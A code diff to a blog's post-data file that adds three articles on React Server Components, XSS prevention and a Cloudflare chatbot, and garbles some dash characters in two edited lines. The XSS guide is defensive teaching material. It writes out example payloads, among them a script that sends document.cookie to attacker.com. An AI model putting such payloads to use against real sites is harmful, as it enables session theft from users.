@@ -727,7 +727,7 @@ LSTMs provide a powerful tool for time-series forecasting. While the data prepar
     tags: ['Docker', 'CI/CD', 'GitHub Actions', 'DevOps'],
     content: `
 ## Why Docker? "It Works on My Machine" is Not Enough
-Docker solves the problem of environment inconsistency. By packaging your application, its dependencies, and its configuration into a container, you ensure that it runs the same way everywhere—from your local machine to staging and production.
+Docker solves the problem of environment inconsistency. By packaging your application, its dependencies, and its configuration into a container, you ensure that it runs the same way everywhere���from your local machine to staging and production.
 ### Creating a Simple Dockerfile for a Node.js App
 \`\`\`dockerfile
 # Use an official Node.js runtime as a parent image
@@ -886,7 +886,7 @@ Understanding the attacker's playbook is the first step to building a robust def
   {
     slug: "the-intj-developer-mindset",
     title: "The INTJ Developer: A Strategic Mindset for Building Systems",
-    summary: "An exploration of how the INTJ personality type's traits—strategic thinking, independence, and a drive for efficiency—translate into a powerful software development mindset.",
+    summary: "An exploration of how the INTJ personality type's traits��strategic thinking, independence, and a drive for efficiency—translate into a powerful software development mindset.",
     date: "2024-12-02",
     category: "Personal Growth",
     imageUrl: "https://images.unsplash.com/photo-1517694712202-14dd9538aa97?q=80&w=2070&auto=format&fit=crop",
@@ -905,6 +905,171 @@ The INTJ personality type, often called "The Architect," is characterized by a c
 *   **Resistance to Established (but Inefficient) Norms:** An INTJ will quickly become frustrated with processes or technologies that are used "just because that's how we've always done it."
 ## Harnessing the Mindset
 For an INTJ developer, fulfillment comes from building meaningful, well-architected systems that solve complex problems efficiently. By understanding their own strengths and weaknesses, they can position themselves in roles (like backend, architecture, or AI/ML engineering) where their strategic mindset can truly shine.
+    `,
+  },
+  {
+    slug: "react-server-components-vs-client-components",
+    title: "React Server Components vs. Client Components: A Practical Guide",
+    summary: "A deep dive into the new React paradigm, explaining what Server Components are, how they differ from Client Components, and when to use each for optimal performance and user experience.",
+    date: "2024-12-05",
+    category: "Web Development",
+    imageUrl: "https://images.unsplash.com/photo-1633356122102-3fe601e05bd2?q=80&w=2070&auto=format&fit=crop",
+    tags: ['React', 'Server Components', 'Next.js', 'Performance'],
+    content: `
+## A New Mental Model for React
+React Server Components (RSCs) represent one of the biggest shifts in the React ecosystem since Hooks. They allow us to write components that run exclusively on the server, providing significant benefits in performance and data fetching.
+### What are Server Components?
+*   **Run on the server, once per request.**
+*   **Have zero client-side JavaScript.** This reduces the bundle size sent to the browser, leading to faster initial page loads.
+*   **Can directly access server-side resources** like databases, file systems, or internal APIs without needing to create a separate API endpoint.
+*   **Cannot use state or lifecycle effects** (\`useState\`, \`useEffect\`) because they are not interactive.
+\`\`\`jsx
+// Example of a Server Component
+// This component can be async!
+async function BlogPost({ id }) {
+  const post = await db.posts.find(id); // Direct database access
+  return (
+    <article>
+      <h1>{post.title}</h1>
+      <p>{post.body}</p>
+    </article>
+  );
+}
+\`\`\`
+### What are Client Components?
+Client Components are the traditional React components we've been writing for years. They are the ones that make our applications interactive.
+*   **Run on the server (for SSR/SSG) AND on the client.**
+*   **Include JavaScript in the client bundle.**
+*   **Can use state, effects, and browser-only APIs.**
+*   **Must be explicitly marked** with the \`"use client"\` directive at the top of the file.
+\`\`\`jsx
+// Example of a Client Component
+"use client";
+import { useState } from 'react';
+export function LikeButton() {
+  const [likes, setLikes] = useState(0);
+  return (
+    <button onClick={() => setLikes(likes + 1)}>
+      Like ({likes})
+    </button>
+  );
+}
+\`\`\`
+### The Golden Rule: Server by Default
+In modern frameworks like Next.js (App Router), **all components are Server Components by default.** You only opt-in to Client Components when you need interactivity. This encourages a performance-first approach.
+You can import Server Components into Client Components (as children), but you cannot import Client Components into Server Components directly (you must pass them as props).
+## Conclusion
+Understanding the RSC paradigm is crucial for building modern, high-performance React applications. By keeping as much of your application as Server Components as possible and only using Client Components for interactive islands, you can build websites that are faster, lighter, and more efficient.
+    `,
+  },
+  {
+    slug: "cross-site-scripting-xss-explained",
+    title: "Cross-Site Scripting (XSS) Explained: A Developer's Guide to Prevention",
+    summary: "An in-depth look at the different types of XSS attacks (Stored, Reflected, and DOM-based) and the essential techniques developers must use to prevent them.",
+    date: "2024-12-08",
+    category: "Cybersecurity",
+    imageUrl: "https://images.unsplash.com/photo-1510915228340-29c85a43dcfe?q=80&w=2070&auto=format&fit=crop",
+    tags: ['Cybersecurity', 'XSS', 'Web Security'],
+    content: `
+## What is XSS?
+Cross-Site Scripting (XSS) is a web security vulnerability that allows an attacker to inject malicious scripts (usually JavaScript) into a web page viewed by other users. These scripts can then steal user data (like cookies or session tokens), deface the website, or redirect the user to a malicious site.
+### Type 1: Stored XSS
+This is the most dangerous type. The attacker's malicious script is permanently stored on the target server, such as in a database via a comment field or user profile. When a victim views the page, the server sends the script to their browser, which executes it.
+*   **Example:** A user posts a comment containing \`<script>document.location='http://attacker.com/steal?cookie='+document.cookie</script>\`. Every user who views that comment will have their cookie sent to the attacker's server.
+### Type 2: Reflected XSS
+The malicious script is "reflected" off a web server. It's typically delivered to the victim via a link (e.g., in an email). The script is embedded in the URL and is only executed when the victim clicks the link.
+*   **Example:** A search page that displays the search term without sanitization. An attacker could craft a URL like \`http://example.com/search?q=<script>alert('XSS')</script>\`. When a user clicks this, the script runs in their browser.
+### Type 3: DOM-based XSS
+This is a more advanced form where the vulnerability exists entirely in the client-side code. The server is not directly involved. The script is executed when the client-side JavaScript modifies the DOM with untrusted data.
+*   **Example:** JavaScript that takes a URL fragment (\`#\`) and writes it to the page. \`http://example.com/page#<img src=x onerror=alert(1)>\`.
+## How to Prevent XSS
+1.  **Output Encoding:** This is the most important defense. Before rendering any user-provided data in your HTML, encode it to prevent it from being interpreted as active content. Most modern templating engines and frontend frameworks (like React) do this automatically.
+    *   In React: \`<div>{userData}</div>\` is safe. React automatically escapes the content.
+    *   **Danger Zone:** Using \`dangerouslySetInnerHTML\` bypasses this protection and should be avoided with untrusted content.
+2.  **Content Security Policy (CSP):** A CSP is an HTTP header that tells the browser which sources of content (scripts, styles, images) are trusted. A well-configured CSP can block malicious scripts from running even if an XSS vulnerability exists.
+3.  **Input Validation:** While not a complete defense against XSS, validating user input on the server-side to ensure it matches the expected format (e.g., an email address, a number) can help reduce the attack surface.
+By consistently applying these principles, you can significantly harden your applications against one of the most common and damaging web vulnerabilities.
+    `,
+  },
+  {
+    slug: "building-an-ai-chatbot-with-cloudflare-and-react",
+    title: "Building a Production-Ready AI Chatbot with Cloudflare and React",
+    summary: "A complete, end-to-end tutorial on building a full-stack AI chatbot using React for the frontend and Cloudflare Workers for the serverless backend, including streaming responses.",
+    date: "2024-12-12",
+    category: "Full-Stack",
+    imageUrl: "https://images.unsplash.com/photo-1687892434439-a3353533b2a8?q=80&w=2070&auto=format&fit=crop",
+    tags: ['React', 'Cloudflare Workers', 'AI', 'Full-Stack', 'Tutorial'],
+    content: `
+## The Modern Full-Stack AI Architecture
+Building AI applications today doesn't require complex Python backends and GPU management. We can create a highly scalable, performant, and cost-effective chatbot using a modern serverless stack.
+*   **Frontend:** React (with Vite) for a fast, interactive user interface.
+*   **Backend:** Cloudflare Workers for serverless compute.
+*   **AI Model:** Cloudflare Workers AI to access powerful LLMs like Llama or Gemma.
+### Step 1: The React Frontend
+We'll build a simple chat interface using React, managing the conversation state and user input. We'll use a library like \`react-hot-toast\` for notifications and \`lucide-react\` for icons.
+\`\`\`jsx
+// ChatInterface.jsx
+const [messages, setMessages] = useState([]);
+const [input, setInput] = useState('');
+const handleSubmit = async (e) => {
+  e.preventDefault();
+  // Add user message to state
+  // ...
+  // Call our backend worker
+  const response = await fetch('/api/chat', {
+    method: 'POST',
+    body: JSON.stringify({ messages: [...messages, { role: 'user', content: input }] })
+  });
+  // Handle streaming response from the worker
+  // ...
+}
+\`\`\`
+### Step 2: The Cloudflare Worker Backend
+Our backend will be a single serverless function that receives the conversation history and streams back the AI's response.
+\`\`\`typescript
+// worker.ts
+import { Ai } from '@cloudflare/ai';
+export default {
+  async fetch(request, env) {
+    const { messages } = await request.json();
+    const ai = new Ai(env.AI);
+    const stream = await ai.run('@cf/meta/llama-2-7b-chat-int8', {
+      messages,
+      stream: true,
+    });
+    return new Response(stream, {
+      headers: { 'content-type': 'text/event-stream' },
+    });
+  },
+};
+\`\`\`
+### Step 3: Handling Streaming Responses
+To create the "typing" effect, we need to handle the streamed response on the frontend. We can use the ReadableStream API to process the chunks as they arrive.
+\`\`\`javascript
+// Inside handleSubmit on the frontend
+const reader = response.body.getReader();
+const decoder = new TextDecoder();
+let fullResponse = "";
+while (true) {
+  const { done, value } = await reader.read();
+  if (done) break;
+  const chunk = decoder.decode(value);
+  // This is a simplified example; you may need to parse SSE format
+  const lines = chunk.split('\\n');
+  for (const line of lines) {
+    if (line.startsWith('data: ')) {
+      const data = JSON.parse(line.substring(6));
+      if (data.response) {
+        fullResponse += data.response;
+        // Update the last message in state with the new chunk
+        setMessages(prev => /* ... */);
+      }
+    }
+  }
+}
+\`\`\`
+## Conclusion
+This stack provides an incredibly powerful and simple way to build production-ready AI applications. The serverless backend handles scaling automatically, and the direct integration with Workers AI removes the complexity of managing models. This allows developers to focus on what matters most: building a great user experience.
     `,
   },
 ];
